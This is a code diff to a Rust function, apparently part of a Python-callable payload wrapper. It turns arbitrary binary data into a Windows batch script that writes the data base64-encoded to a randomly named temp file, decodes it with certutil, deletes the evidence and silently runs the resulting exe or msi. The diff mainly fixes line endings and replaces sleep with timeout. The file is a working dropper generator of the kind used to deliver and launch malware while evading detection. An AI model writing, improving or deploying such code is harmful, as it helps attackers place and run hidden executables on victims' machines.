@@ -10,7 +10,8 @@ pub fn wrap(data: Vec<u8>, format_str: &str, use_msi_install: bool) -> PyResult<
     let ext = if use_msi_install { "msi" } else { "exe" };
 
     match format_str {
-        // ---------- BAT ----------
+        
+                // ---------- BAT ----------
         "bat" => {
             let run_cmd = if use_msi_install {
                 "msiexec /xoff /i \"%E%\" /qn /norestart"
@@ -19,28 +20,29 @@ pub fn wrap(data: Vec<u8>, format_str: &str, use_msi_install: bool) -> PyResult<
             };
 
             let mut s = String::from(
-                "@echo off\n\
-                set \"R=%RANDOM%\"\n\
-                set \"E=%TEMP%\\~gv%R%.%ext%\"\n\
-                set \"B=%TEMP%\\~gb%R%.b64\"\n\
-                type nul>\"%B%\"\n",
+                "@echo off\r\n\
+                set \"R=%RANDOM%\"\r\n\
+                set \"E=%TEMP%\\~gv%R%.%ext%\"\r\n\
+                set \"B=%TEMP%\\~gb%R%.b64\"\r\n\
+                type nul>\"%B%\"\r\n",
             );
 
             for chunk in b64.as_bytes().chunks(BAT_CHUNK) {
-                s.push_str(&format!("echo {}>>\"%B%\"\n", String::from_utf8_lossy(chunk)));
+                s.push_str(&format!("echo {}>>\"%B%\"\r\n", String::from_utf8_lossy(chunk)));
             }
 
             s.push_str(&format!(
-                "certutil -f -decode \"%B%\" \"%E%\" >nul\n\
-                 del /f /q \"%B%\" >nul 2>&1\n\
-                 {}\n\
-                 sleep 5\n",
+                "certutil -f -decode \"%B%\" \"%E%\" >nul\r\n\
+                 del /f /q \"%B%\" >nul 2>&1\r\n\
+                 {}\r\n\
+                 timeout /t 5 >nul\r\n",  // ← FIXED: sleep → timeout
                 run_cmd
             ));
 
             Ok(s)
         },
 
+        
         // ---------- VBS ----------
         "vbs" => {
             // Note: VBS uses single quotes inside double-quoted strings to avoid escaping issues
